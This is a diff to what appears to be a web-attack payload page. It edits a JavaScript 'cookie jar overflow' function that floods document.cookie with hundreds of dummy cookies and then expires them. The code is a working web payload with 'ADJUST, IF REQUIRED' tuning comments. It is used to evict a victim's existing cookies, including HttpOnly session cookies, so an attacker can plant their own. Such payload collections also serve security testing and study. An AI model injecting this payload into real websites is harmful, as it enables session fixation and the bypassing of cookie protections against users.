@@ -26,15 +26,16 @@ Typical use case scenarios:
 
 ```
 function cookieJarOverflow() {
-  const cookieJarLimit = 400;   // ADJUST, IF REQUIRED
+  const cookieJarLimit = 400;        // ADJUST, IF REQUIRED
+  const cookieNameBase = 'cookie';   // ADJUST, IF REQUIRED
   let cookiePostfixValid = '=a;';
   const cookiePostfixInvalid = '=a; expires=Thu, 01 Jan 1970 00:00:01 GMT;';
   if (location.protocol == 'https:') {
-    cookiePostfixValid += ' Secure';
+    cookiePostfixValid += ' Secure;';
   }
   function fillCookieJar(inputCookieJarLimit, inputCookiePostfix) {
     for(let index=0; index<inputCookieJarLimit; index++) {
-      document.cookie = 'cookie' + index + inputCookiePostfix;
+      document.cookie = cookieNameBase + index + inputCookiePostfix;
     }
   }
   fillCookieJar(cookieJarLimit, cookiePostfixValid);
